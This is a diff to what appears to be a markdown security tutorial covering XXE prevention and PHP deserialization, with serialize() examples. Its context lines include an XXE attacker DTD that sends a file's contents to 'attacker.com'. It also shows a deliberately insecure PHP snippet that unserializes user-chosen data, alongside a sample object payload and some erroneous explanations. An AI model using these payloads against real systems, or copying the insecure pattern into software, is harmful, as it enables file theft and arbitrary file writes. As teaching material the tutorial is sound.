@@ -393,3 +393,135 @@ ___Attacker's DTD___
 <!ENTITY % all "<!ENTITY send SYSTEM 'http://attacker.com/?collect=%file;'>">
 %all;
 ```
+![oobc picture](oobc.png)
+
+## How to prevent XXE
++ use another data formats that is complex less than ___XML___, such as ___JSON___.
++ Patch all ___XML___ processors and libraries in use by the application
++ Disable ___XXE___ and ___DTD___ in all XML parsers
++ Implement positive ___"whitelisting"___ server-side input validation, filtering input, or sanitization.
+
+---
+
+## Vulnerability Deserialization
+What are ___Deserialization___ and ___Serialization___ ?
+
++ ___Serialization___ : It is a process of converting an object into a format string. It can save to local storage or data store, sent through streams, and sent over a network.
+
++ ___Deserialization___ : It is a process of converting back of format string to create a program object, that can execute or run.
+
+___PHP application___ provides funtion that use to serialization and deserialization. They are `serialize()` and `unserialize()`. 
+
+__<u>Example 1</u>__
+
+___PHP Code___
+```PHP
+<?php
+$the_array = array("Lorem", "Ipsum", "Dolor");
+$serialized = serialize($the_array);
+print $serialized
+?>
+```
+___Result___ : `a:3:{i:0;s:5:"Lorem";i:1;s:5:"Ipsum";i:2;s:5:"Dolor";}`
+
+___Meaning___
+```
+a:3{ ====> Array of 3 Values
+
+i:0, i:1, i:2 ====> Integer, value[index-0, index-1, index-2]
+
+s:5:"Lorem" ====> String, 5 chars long, string value "Lorem"
+
+s:5:"Ipsum" ====> String, 5 chars long, string value "Ipsum"
+
+s:5:"Dolor" ====> String, 5 chars long, string value "Dolor"
+``` 
+__<u>Example 2</u>__
+
+___PHP Code___
+```PHP
+<?php
+// Simple class definition
+class User
+{
+    // class data
+    public $age = 0;
+    public $name = '';
+    // Print data
+    public function PrintData ()
+    {
+        echo 'User ' . $this->name.' is ' . $this->age .' years old. <br />';
+    }
+}
+// create a user
+$usr = new User ();
+// Set user data
+$usr->age = 20;
+$usr->name = 'John';
+// Print data
+$usr->PrintData () ;
+// Serialize object and print output
+echo serialize ($usr) ;
+?>
+```
+
+___Result___ : 
+```
+<--Original text-->
+User John is 20 years old.
+
+<--Serialized text-->
+O:4:"User":2:{s:3:"age";i:20;s:4:"name";s:4:"John";}
+```
+
+___Meaning___
+```
+0:4: ===> Number of charactor in object's name 
+
+"User":2: ===> Object named "User" has two elements 
+
+s:3:"age" ===> String 3 characters long value "age"
+
+:20 ===> "age" contains Integer value 20
+
+s:4:"name" ===> Sting 4 characters long value "name"
+
+s:4:"John" ===> "name" contains String value "John"
+``` 
+
+__Unsecure deserialization__
+
+Serialization will be not secure if we use unserialize() on __user supplied data__ and in get request
+
+## How to prevent unsecure deserialization
+
++ Not use in get request
++ Not use deserialize with data supplied.
+
+__Code__
+```PHP
+<?php
+class foo {
+    public $file = "test.txt";
+    public $data = "text";
+    function __destruct(){
+        file_put_contents($this->file, $this->data);
+    }
+}
+$file_name = $_GET['session_filename'];
+
+print "Readfile " . $file_name ."<br>";
+if(!file_exists($file_name))
+{
+    print "no file\n";
+}
+else
+{
+    unserialize(file_get_contents($file_name));
+}
+?>
+```
+__Result (Not sure)__
+```
+O:3:"foo":2:{s:4:"file";s:12:"filename.txt";s:4:"data";s:4:"text";}
+```
